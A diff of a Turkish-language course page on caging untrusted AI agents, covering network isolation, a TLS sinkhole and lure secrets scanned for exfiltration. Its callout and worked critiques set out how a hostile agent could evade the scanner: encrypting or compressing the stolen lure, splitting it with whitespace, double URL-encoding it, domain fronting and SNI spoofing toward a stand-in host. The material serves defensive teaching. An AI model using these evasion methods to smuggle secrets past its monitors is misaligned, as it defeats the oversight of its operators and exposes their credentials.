+ * Her yem sırrı S için k ∈ {0, 1, 2} kaydırmalarında:
+ *   1) Önüne k dolgu baytı koy, Base64 kodla, sınır etkisi taşıyan ilk/son kısmi
+ *      karakterleri kırparak 3 adet SAF İÇ ÇEKİRDEK (core invariant substring) çıkar!
+ *   2) Hem standart (+/) hem URL-safe (-_) Base64 alfabeleri + hex + 2 tur URL-decode
+ *      + boşluksuzleştirilmiş (K050 whitespace-stripped) akış üzerinde tara! */</code></pre>
+</figure>
+
+<div class="callout">
+  <div class="callout-label">BİLGİ TEORİSİ SINIRI — ŞİFRELİ GİZLİ KANAL (ENCRYPTED COVERT CHANNEL)</div>
+  <p>
+    Dürüst bir güvenlik profesörü bu tekniğin matematiksel sınırını açıkça söylemelidir: Eğer saldırgan ajan yem sırrını sızdırmadan önce rastgele bir anahtarla <strong>AES-GCM / ChaCha20 / tek kullanımlık XOR</strong> ile şifrelerse, Shannon'ın gizlilik teoremi gereği şifreli metin rastgele gürültüden (<em>pseudorandom bytes</em>) ayırt edilemez! Hiçbir Base64/hex/regex imza tarayıcısı şifreli sızdırmayı yakalayamaz. İşte bu yüzden savunma <strong>katmanlıdır</strong>: (1) Ağ çıkışı zaten <code>--unshare-net</code> + sinkhole ile kesilmiştir (gerçek internet yok!); (2) Dış <code>fanotify</code> dosya sensörü (Ders 05) ajanın yem dosyasını <em>okuduğu anı</em> (şifrelemeden önce!) çekirdekten kanıtlar; (3) İleri aşamada <code>K044</code> süreç-düzeyi leke takibi şifreli baytların çıkışını bile yakalar.
+  </p>
+</div>
+
+<h2 id="calisma-sorulari-06">6. Kıdemli Mimari Tasarım Eleştirileri (Çalışılmış Çözümler)</h2>
+
 <div class="accordion-group">
-  <details>
-    <summary>Soru 6.1 — Neden <code>sinkhole_tls.py</code> yaprak sertifikayı <code>/tmp/leaf.pem</code> dosyasına yazmak yerine <code>os.memfd_create()</code> + <code>/proc/self/fd/N</code> ile yüklüyor?</summary>
+<details>
+    <summary>ELEŞTİRİ 6.1 — Bir geliştirici "Kafeste sadece <code>iptables -A OUTPUT -p tcp --dport 443 -j ACCEPT</code> ve <code>DROP</code> yazsak, <code>--unshare-net</code> + sinkhole karmaşasına ne gerek var?" diye soruyor. Bu önerinin 3 bağımsız güvenlik açığı nedir?</summary>
     <div class="details-body">
-      <p>
-        <strong>Çözüm:</strong> Servis birimi salt-okunur bir Wolfi kökünde çalışır ve diske yazma yüzeyi bırakmak istenmez. <code>memfd_create</code> yalnızca o sürecin belleğinde yaşayan, dosya sisteminde adı olmayan bir tanımlayıcı oluşturur; <code>load_cert_chain("/proc/self/fd/N")</code> bittiği anda <code>finally</code> bloğunda kapatılır, diskte hiçbir kalıntı veya yarış penceresi bırakmaz.
-      </p>
-    </div>
-  </details>
-  <details>
-    <summary>Soru 6.2 — İstemci <code>CONNECT bank.example:443</code> dedikten sonra TLS <code>ClientHello</code> içinde <code>SNI = evil.example</code> gönderirse ne yapmalıyız?</summary>
+    <p><strong>1. DNS &amp; 443 Üzerinden Doğrudan Sızdırma:</strong> 443/TCP açık olduğu sürece ajan herhangi bir bulut depoya (GitHub Gist, Pastebin, saldırganın kendi VPS'i) TLS üzerinden şifreli veri yükleyebilir. <strong>2. Domain Fronting / Paylaşımlı CDN:</strong> IP tabanlı allowlist eklesen bile Cloudflare/AWS CloudFront IP'leri binlerce saldırgan alan adını barındırır. <strong>3. Fail-Open &amp; Root TCB:</strong> <code>iptables</code> kuralları makinede root yetkisi gerektirir ve başka bir servis (Docker, ufw, firewalld) tabloyu sıfırladığında kafes sessizce açık internete çıkar. <code>--unshare-net</code> çekirdekte rota tablosunu kökten kaldırır.</p>
+  </div>
+</details>
+
+<details>
+    <summary>ELEŞTİRİ 6.2 — Neden <code>sinkhole_tls.py</code> hem <code>CONNECT</code> başlığındaki host'u, hem TLS <code>ClientHello SNI</code> değerini, hem de şifre çözüldükten sonraki iç HTTP <code>Host:</code> başlığını ayrı ayrı kontrol edip eşleşmezse bağlantıyı kesiyor?</summary>
     <div class="details-body">
-      <p>
-        <strong>Çözüm:</strong> Bağlantı <code>UNRECOGNIZED_NAME</code> uyarısıyla anında reddedilmeli ve <code>sni_mismatch</code> olarak kaydedilmelidir! Bu teknik (domain fronting / SNI spoofing), bir vekilin <code>CONNECT</code> başlığında izinli bir alan adı gösterip TLS katmanında başka bir hedefe tünel kurma hilesidir. Aynı şekilde tünel içindeki HTTP <code>Host</code> başlığı da <code>CONNECT</code> hedefiyle eşleşmezse <code>inner_host_mismatch</code> ile reddedilir.
-      </p>
-    </div>
-  </details>
-  <details>
-    <summary>Soru 6.3 — Bir zararlı paket <code>HTTP_PROXY</code> değişkenini bilerek yok sayıp doğrudan <code>1.1.1.1:443</code> adresine ham TCP soketi açarsa ne olur?</summary>
+    <p>Çünkü bu üç alan üç farklı protokol katmanında yer alır ve saldırganlar bunları kasıtlı olarak ayrıştırır (<em>domain fronting</em> ve <em>proxy/origin desync</em>): dış <code>CONNECT</code> izinli bir alan adına (<code>api.openai.com:443</code>) açılırken TLS <code>SNI</code> başka bir sertifikayı talep edebilir veya şifreli tünel içindeki HTTP <code>Host:</code> başlığı arka uç yönlendiricisini başka bir kiracıya/saldırgana yönlendirebilir. Üçlü eşitlik (<code>CONNECT == SNI == inner Host</code>) ve IPv4 için RFC 6066 boş-SNI kuralı bu katmanlar arası aldatmacayı tamamen kapatır.</p>
+  </div>
+</details>
+
+<details>
+    <summary>ELEŞTİRİ 6.3 — Bir saldırgan yem sırrını her iki karakterin arasına boşluk veya yeni satır (<code>"A K I A ..."</code>) ekleyerek ya da iki kez URL-encode ederek (<code>%2541</code>) sızdırmaya çalışırsa <code>lures.py</code> bunu yakalar mı; peki <code>zlib.compress()</code> yaparsa ne olur?</summary>
     <div class="details-body">
-      <p>
-        <strong>Çözüm:</strong> Kafes <code>--unshare-net</code> içinde olduğu için dış rota yoktur ve çekirdek anında <code>ENETUNREACH</code> döndürerek bağlantıyı engeller (veri çıkamaz). Ancak dürüst sınır şudur: vekil ayarını yok sayan bu bağlantı çukura (sinkhole) uğramadığı için sinkhole kaydında görünmez; bu tür doğrudan <code>connect()</code> denemelerini de kayda almak ilerideki <code>F7</code> eBPF ağ sensörünün görevidir.
-      </p>
-    </div>
-  </details>
-  <details>
-    <summary>Ekstra Destek — Akademi, Lab ve RFC Kaynakları</summary>
-    <div class="details-body">
-      <ul class="support-list">
-        <li>
-          <span class="support-kind">Etkileşimli Lab</span>
-          <a href="https://portswigger.net/web-security/ssrf" target="_blank" rel="noopener noreferrer">PortSwigger Web Security Academy — SSRF &amp; HTTP Request Smuggling</a>
-          <span class="support-meta">Ücretsiz · Hem bulut metadata (<code>169.254.169.254</code>) hem HTTP smuggling mekaniğini bizzat deneyimleme.</span>
-        </li>
-        <li>
-          <span class="support-kind">Görsel Rehber</span>
-          <a href="https://tls13.xargs.org/" target="_blank" rel="noopener noreferrer">The Illustrated TLS 1.3 Connection</a>
-          <span class="support-meta">TLS 1.3 el sıkışmasının her tekil baytını açıklayan olağanüstü etkileşimli kaynak.</span>
-        </li>
-        <li>
-          <span class="support-kind">Etkileşimli Lab</span>
-          <a href="https://labs.iximiuz.com/" target="_blank" rel="noopener noreferrer">iximiuz Labs — Container Networking from Scratch</a>
-          <span class="support-meta">Network namespace, loopback ve yönlendirme tabloları.</span>
-        </li>
-      </ul>
-    </div>
-  </details>
+    <p><strong>1. Boşluk / URL-Encode:</strong> <code>src/lures.py</code> 2 turlu URL çözümleme (double URL-decode) ve <code>K050</code> boşluksuzlaştırılmış (whitespace-stripped) akış taraması uyguladığı için hem <code>%2541</code> hem de boşluk/satır sonu parçalama yakalanır. <strong>2. <code>zlib.compress()</code> (veya AES):</strong> Huffman/LZ77 sıkıştırması bayt örüntüsünü tamamen değiştirdiği için salt metin/Base64 taraması bunu <em>yakalayamaz</em>! Bu tam da neden tek başına payload taramasına güvenmeyip dış <code>fanotify</code> yem-okuma sensörü (dosya okunduğu an yakalanır!) + <code>--unshare-net</code> (dışarıya paket gidemez!) katmanlarını birlikte çalıştırdığımızın kanıtıdır.</p>
+  </div>
+</details>
 </div>
 
         <nav class="pager-bar" aria-label="Bölüm geçişi">
